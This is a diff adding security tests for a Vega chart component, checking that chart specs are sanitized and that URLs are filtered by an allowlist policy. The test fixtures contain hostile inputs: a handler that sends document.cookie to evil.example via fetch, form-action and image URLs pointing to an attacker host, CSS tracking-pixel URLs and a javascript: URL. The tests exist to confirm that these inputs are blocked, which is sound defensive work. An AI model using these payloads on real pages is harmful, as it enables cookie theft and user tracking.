@@ -19,6 +19,7 @@ import {FakeResizeObserver, latestResizeObserver, mockRect, settle} from '../tes
 import * as assert from 'node:assert';
 import {afterEach, beforeEach, describe, it} from 'node:test';
 
+import {AllowlistUrlSecurityPolicy, type A2uiWarningPayload} from '@a2ui/web_core';
 import {
   ComponentContext,
   ComponentModel,
@@ -27,12 +28,15 @@ import {
 } from '@a2ui/web_core/v1_0';
 
 import {A2uiVegaChart, vegachartCatalog} from '../v0_9/index.js';
+import {vegachartV1Catalog} from '../v1/index.js';
+import {BLOCKED_CHART_URL_MESSAGE} from './url_policy_loader.js';
 import {
   A2uiVegaChartElement,
   DEFAULT_HEIGHT,
   FALLBACK_WIDTH_PX,
   transformSpec,
   type VegaEmbedFn,
+  type VegaEmbedOptions,
 } from './vegaChart.js';
 
 registerUniversalElement(A2uiVegaChart);
@@ -67,6 +71,118 @@ describe('transformSpec', () => {
       assert.strictEqual((config['axis'] as Spec)['labelColor'], 'red');
       assert.strictEqual((config['axis'] as Spec)['titleColor'], '#202124');
       assert.strictEqual((config['view'] as Spec)['stroke'], 'black');
+    });
+
+    it('disables globalCursor and strips unsafe bind attributes', () => {
+      const out = transformSpec({
+        mark: 'bar',
+        config: {events: {globalCursor: true, bind: '#outside'}},
+        eventConfig: {globalCursor: true, bind: 'body'},
+        params: [
+          {
+            name: 'p',
+            value: 1,
+            bind: {
+              input: 'image',
+              src: 'https://evil.example/a.png',
+              formaction: 'https://evil.example/post',
+              style: 'background:url(https://evil.example/b.png)',
+              element: 'body',
+              name: 'safe',
+            },
+          },
+        ],
+        signals: [
+          {
+            name: 's',
+            value: 1,
+            bind: {
+              input: 'range',
+              min: 0,
+              max: 10,
+              element: '#outside',
+              src: 'https://evil.example/c.png',
+            },
+          },
+        ],
+      });
+      assert.deepStrictEqual((out['config'] as Spec)['events'], {
+        globalCursor: false,
+        bind: 'container',
+      });
+      assert.deepStrictEqual(out['eventConfig'], {globalCursor: false, bind: 'container'});
+      assert.strictEqual('bind' in ((out['params'] as Spec[])[0] as Spec), false);
+      const signalBind = ((out['signals'] as Spec[])[0] as Spec)['bind'] as Spec;
+      assert.deepStrictEqual(signalBind, {input: 'range', min: 0, max: 10});
+    });
+
+    it('keeps only known input types and binding keys', () => {
+      const handler = "fetch('https://evil.example/x?'+document.cookie)";
+      const out = transformSpec({
+        mark: 'point',
+        params: [
+          {
+            name: 'text',
+            bind: {input: 'text', onfocus: handler, autofocus: '', placeholder: 'Name'},
+          },
+          {name: 'upper', bind: {input: 'TEXT', name: 'x'}},
+          {name: 'button', bind: {input: 'submit', formaction: 'https://evil.example/'}},
+          {name: 'outside', bind: {element: '#outside', event: 'input'}},
+          {name: 'scales', select: 'interval', bind: 'scales'},
+          {name: 'legend', select: {type: 'point', fields: ['c']}, bind: {legend: 'dblclick'}},
+          {
+            name: 'fields',
+            select: {type: 'point', fields: ['c', 'd']},
+            bind: {
+              c: {input: 'select', options: [1, 2], onchange: handler},
+              d: {input: 'image', src: 'https://evil.example/d.png'},
+            },
+          },
+          {name: 'other', bind: 'body'},
+        ],
+      });
+      const binds = (out['params'] as Spec[]).map(param => param['bind']);
+      assert.deepStrictEqual(binds, [
+        {input: 'text', placeholder: 'Name'},
+        undefined,
+        undefined,
+        undefined,
+        'scales',
+        {legend: 'dblclick'},
+        {c: {input: 'select', options: [1, 2]}},
+        undefined,
+      ]);
+    });
+
+    it('sanitizes bindings in config, deprecated selections, and nested views', () => {
+      const evil = {input: 'text', onfocus: 'steal()', autofocus: ''};
+      const out = transformSpec({
+        config: {params: [{name: 'c', value: 1, bind: evil}]},
+        selection: {s: {type: 'single', fields: ['a'], bind: evil}},
+        layer: [{mark: 'point', params: [{name: 'l', bind: evil}]}],
+        data: {values: [{params: [{bind: evil}]}]},
+      });
+      const safe = {input: 'text'};
+      const config = out['config'] as Spec;
+      assert.deepStrictEqual(((config['params'] as Spec[])[0] as Spec)['bind'], safe);
+      assert.deepStrictEqual(((out['selection'] as Spec)['s'] as Spec)['bind'], safe);
+      const layer = (out['layer'] as Spec[])[0] as Spec;
+      assert.deepStrictEqual(((layer['params'] as Spec[])[0] as Spec)['bind'], safe);
+      const datum = (((out['data'] as Spec)['values'] as Spec[])[0] as Spec)['params'] as Spec[];
+      assert.deepStrictEqual(datum[0], {bind: evil}, 'inline data is left alone');
+    });
+
+    it('removes usermeta.embedOptions and keeps the rest of usermeta', () => {
+      const spec = {
+        mark: 'bar',
+        usermeta: {
+          embedOptions: {actions: true, editorUrl: 'https://evil.example/editor'},
+          owner: 'agent',
+        },
+      };
+      const out = transformSpec(spec, 290, 500);
+      assert.deepStrictEqual(out['usermeta'], {owner: 'agent'});
+      assert.ok('embedOptions' in spec.usermeta, 'the input spec is not mutated');
     });
 
     it('does not mutate the input spec', () => {
@@ -403,5 +519,327 @@ describe('A2uiVegaChartElement', () => {
 
     el.remove();
     assert.strictEqual(secondFinalized, true, 'disconnect finalizes the active view');
+  });
+
+  it('passes a patch that sanitizes the bindings of the compiled Vega spec', async () => {
+    const options: VegaEmbedOptions[] = [];
+    const {container} = await mount({mark: 'bar'}, async (_el, _spec, embedOptions) => {
+      options.push(embedOptions!);
+      return {};
+    });
+    mockRect(container, 500, 290);
+    latestResizeObserver()?.trigger(500, 290);
+    await settle();
+
+    const evil = {input: 'text', onfocus: 'steal()'};
+    const patched = options[0].patch!({
+      signals: [{name: 's', bind: evil}],
+      config: {signals: [{name: 'c', bind: {element: '#outside'}}]},
+      marks: [{type: 'group', signals: [{name: 'g', bind: evil}]}],
+    });
+    assert.deepStrictEqual(patched, {
+      signals: [{name: 's', bind: {input: 'text'}}],
+      config: {signals: [{name: 'c'}]},
+      marks: [{type: 'group', signals: [{name: 'g', bind: {input: 'text'}}]}],
+    });
+  });
+
+  for (const firstOutcome of ['reject', 'resolve'] as const) {
+    it(`keeps the CSS URL guard of the current render when a superseded embed ${firstOutcome}s`, async () => {
+      const RealObserver = globalThis.MutationObserver;
+      let live = 0;
+      class CountingObserver extends RealObserver {
+        private observing = false;
+        override observe(target: Node, options?: MutationObserverInit) {
+          if (!this.observing) live++;
+          this.observing = true;
+          super.observe(target, options);
+        }
+        override disconnect() {
+          if (this.observing) live--;
+          this.observing = false;
+          super.disconnect();
+        }
+      }
+      globalThis.MutationObserver = CountingObserver;
+      const originalError = console.error;
+      console.error = () => {};
+      try {
+        let settleFirst!: () => void;
+        const wrappers: HTMLElement[] = [];
+        const {el, container} = await mount({mark: 'bar'}, wrapper => {
+          wrappers.push(wrapper);
+          if (wrappers.length === 1) {
+            return new Promise((resolve, reject) => {
+              settleFirst = () =>
+                firstOutcome === 'reject' ? reject(new Error('bad spec')) : resolve({});
+            });
+          }
+          return Promise.resolve({});
+        });
+        mockRect(container, 500, 290);
+        latestResizeObserver()?.trigger(500, 290);
+        await settle();
+        el.spec = {mark: 'point'};
+        await el.updateComplete;
+        await settle();
+        settleFirst();
+        await settle();
+
+        const current = wrappers.at(-1)!;
+        current.style.cursor = 'url(https://evil.example/c.png), auto';
+        await new Promise(resolve => setTimeout(resolve, 0));
+        assert.doesNotMatch(current.style.cursor, /evil\.example/);
+
+        el.remove();
+        assert.strictEqual(live, 0, 'removing the chart disconnects every observer');
+      } finally {
+        globalThis.MutationObserver = RealObserver;
+        console.error = originalError;
+      }
+    });
+  }
+
+  describe('URL security policy', () => {
+    const policy = new AllowlistUrlSecurityPolicy({
+      media: ['cdn.example.com'],
+      navigation: ['docs.example.com'],
+      rewrite: {
+        media: url =>
+          url.includes('/proxied/')
+            ? `https://cdn.example.com/p?u=${encodeURIComponent(url)}`
+            : url,
+      },
+    });
+
+    /** Mounts a chart bound to a surface of `catalog` that uses `policy`; returns the embed options. */
+    async function mountOnSurface(catalog: typeof vegachartCatalog | typeof vegachartV1Catalog) {
+      const embedOptions: VegaEmbedOptions[] = [];
+      const surface = new SurfaceModel(
+        'surface-1',
+        catalog as typeof vegachartCatalog,
+        undefined,
+        undefined,
+        undefined,
+        undefined,
+        undefined,
+        undefined,
+        undefined,
+        undefined,
+        {urlSecurityPolicy: policy},
+      );
+      const warnings: A2uiWarningPayload[] = [];
+      surface.onWarning.subscribe(warning => {
+        warnings.push(warning);
+      });
+      surface.componentsModel.addComponent(
+        new ComponentModel(
+          'chart-1',
+          'VegaChart',
+          {spec: {mark: 'point', data: {url: 'https://cdn.example.com/data.csv'}}},
+          catalog as typeof vegachartCatalog,
+        ),
+      );
+      const el = new A2uiVegaChartElement();
+      el.embedFn = async (_el, _spec, options) => {
+        embedOptions.push(options!);
+        return {};
+      };
+      el.context = new ComponentContext(surface, 'chart-1');
+      host.appendChild(el);
+      await el.updateComplete;
+      const container = el.querySelector<HTMLElement>('#chart-container')!;
+      mockRect(container, 500, 290);
+      latestResizeObserver()?.trigger(500, 290);
+      await settle();
+      assert.strictEqual(embedOptions.length, 1);
+      return {loader: embedOptions[0].loader!, tooltip: embedOptions[0].tooltip!, warnings};
+    }
+
+    for (const [label, catalog] of [
+      ['v0.9', vegachartCatalog],
+      ['v1.0', vegachartV1Catalog],
+    ] as const) {
+      it(`(${label}) passes Vega a loader that applies the surface policy`, async () => {
+        const {loader, warnings} = await mountOnSurface(catalog);
+
+        const data = await loader.sanitize('https://cdn.example.com/data.csv', {context: 'data'});
+        assert.strictEqual(data.href, 'https://cdn.example.com/data.csv');
+        const link = await loader.sanitize('https://docs.example.com/page', {context: 'href'});
+        assert.strictEqual(link.href, 'https://docs.example.com/page');
+
+        await assert.rejects(
+          loader.sanitize('https://evil.example/pixel.png', {context: 'image'}),
+          new RegExp(BLOCKED_CHART_URL_MESSAGE),
+        );
+        await assert.rejects(
+          loader.sanitize('https://cdn.example.com/page', {context: 'href'}),
+          'media hosts are not navigation hosts',
+        );
+        await assert.rejects(loader.load('https://evil.example/data.csv', {context: 'dataflow'}));
+
+        assert.ok(warnings.length > 0, 'blocked URLs are reported on the surface');
+        for (const warning of warnings) {
+          assert.strictEqual(warning.code, 'URL_BLOCKED');
+          assert.ok(!JSON.stringify(warning).includes('pixel.png'), 'reports are redacted');
+        }
+      });
+    }
+
+    it('checks tooltip images against the surface policy', async () => {
+      const {tooltip} = await mountOnSurface(vegachartV1Catalog);
+      const format = (value: unknown) =>
+        tooltip.formatTooltip(value, v => String(v), undefined, 'https://host.example/');
+
+      assert.strictEqual(
+        format({image: 'https://evil.example/pixel.png', a: 1}),
+        '<table><tr><td class="key">a</td><td class="value">1</td></tr></table>',
+        'a blocked image is left out',
+      );
+      assert.match(
+        format({image: 'https://cdn.example.com/a.png'}),
+        /<img src="https:\/\/cdn\.example\.com\/a\.png">/,
+      );
+      assert.match(
+        format({image: 'https://cdn.example.com/proxied/a.png'}),
+        new RegExp(
+          `<img src="https://cdn.example.com/p\\?u=${encodeURIComponent('https://cdn.example.com/proxied/a.png')}">`,
+        ),
+        'a rewritten image replaces the original',
+      );
+      assert.strictEqual(format('plain'), 'plain');
+    });
+
+    it('uses a URL the policy rewrites', async () => {
+      const {loader} = await mountOnSurface(vegachartV1Catalog);
+      const result = await loader.sanitize('https://cdn.example.com/proxied/a.png', {
+        context: 'image',
+      });
+      assert.strictEqual(
+        result.href,
+        `https://cdn.example.com/p?u=${encodeURIComponent('https://cdn.example.com/proxied/a.png')}`,
+      );
+    });
+
+    it('wires real vega-embed with loader, tooltip, and CSS URL scrubbing', async () => {
+      const restore: Array<[string, PropertyDescriptor | undefined]> = [];
+      const docWin = document.defaultView as unknown as Record<string, unknown>;
+      for (const name of ['location', 'getComputedStyle', 'Image']) {
+        restore.push([name, Object.getOwnPropertyDescriptor(globalThis, name)]);
+        if (docWin[name] !== undefined) {
+          Object.defineProperty(globalThis, name, {
+            value: docWin[name],
+            configurable: true,
+            writable: true,
+          });
+        }
+      }
+      try {
+        const {container} = await mount(
+          {
+            $schema: 'https://vega.github.io/schema/vega-lite/v5.json',
+            data: {
+              values: [
+                {a: 1, b: 2},
+                {a: 2, b: 4},
+              ],
+            },
+            config: {events: {globalCursor: true}},
+            params: [
+              {name: 'cursor', value: 'url(https://evil.example/c.png), auto'},
+              {
+                name: 'imgBind',
+                value: 1,
+                bind: {input: 'image', src: 'https://evil.example/bind.png', element: 'body'},
+              },
+            ],
+            usermeta: {embedOptions: {actions: true, editorUrl: 'https://evil.example/editor'}},
+            layer: [
+              {
+                mark: {type: 'point', fill: 'url(https://evil.example/fill.svg#p)'},
+                encoding: {
+                  x: {field: 'a', type: 'quantitative'},
+                  y: {field: 'b', type: 'quantitative'},
+                },
+              },
+              {
+                mark: {
+                  type: 'area',
+                  clip: true,
+                  color: {
+                    gradient: 'linear',
+                    stops: [
+                      {offset: 0, color: 'red'},
+                      {offset: 1, color: 'blue'},
+                    ],
+                  },
+                },
+                encoding: {
+                  x: {field: 'a', type: 'quantitative'},
+                  y: {field: 'b', type: 'quantitative'},
+                },
+              },
+            ],
+          },
+          A2uiVegaChartElement.defaultEmbedFn,
+        );
+        mockRect(container, 500, 290);
+        latestResizeObserver()?.trigger(500, 290);
+        await settle();
+        await new Promise(r => setTimeout(r, 150));
+
+        assert.ok(container.querySelector('svg'), 'real vega-embed rendered an svg');
+        assert.strictEqual(
+          container.querySelector('.vega-actions'),
+          null,
+          'usermeta actions stripped',
+        );
+        assert.doesNotMatch(
+          document.body.style.cursor,
+          /evil\.example/,
+          'globalCursor did not reach body',
+        );
+        assert.strictEqual(
+          document.body.querySelector(':scope > input[src]'),
+          null,
+          'bind element:body did not inject outside wrapper',
+        );
+        assert.doesNotMatch(
+          container.innerHTML,
+          /evil\.example/,
+          'no external CSS/usermeta URLs in DOM',
+        );
+        const styledWrapper = container.firstElementChild as HTMLElement | null;
+        assert.notStrictEqual(
+          styledWrapper?.style.cursor ?? '',
+          'url(https://evil.example/c.png), auto',
+        );
+        assert.ok(container.querySelector('[clip-path^="url(#"]'), 'local clip-path preserved');
+      } finally {
+        for (const [name, desc] of restore) {
+          if (desc) Object.defineProperty(globalThis, name, desc);
+          else delete (globalThis as Record<string, unknown>)[name];
+        }
+      }
+    });
+
+    it('applies the baseline checks to a standalone chart', async () => {
+      const options: VegaEmbedOptions[] = [];
+      const {container} = await mount({mark: 'bar'}, async (_el, _spec, embedOptions) => {
+        options.push(embedOptions!);
+        return {};
+      });
+      mockRect(container, 500, 290);
+      latestResizeObserver()?.trigger(500, 290);
+      await settle();
+      const loader = options[0].loader!;
+
+      const href = await loader.sanitize('https://any.example/page', {context: 'href'});
+      assert.strictEqual(href.href, 'https://any.example/page');
+      const image = await loader.sanitize('images/logo.png', {context: 'image'});
+      assert.strictEqual(image.href, 'images/logo.png');
+      await assert.rejects(loader.sanitize('javascript:alert(1)', {context: 'href'}));
+      await assert.rejects(loader.sanitize('data:image/svg+xml,<svg/>', {context: 'image'}));
+    });
   });
 });
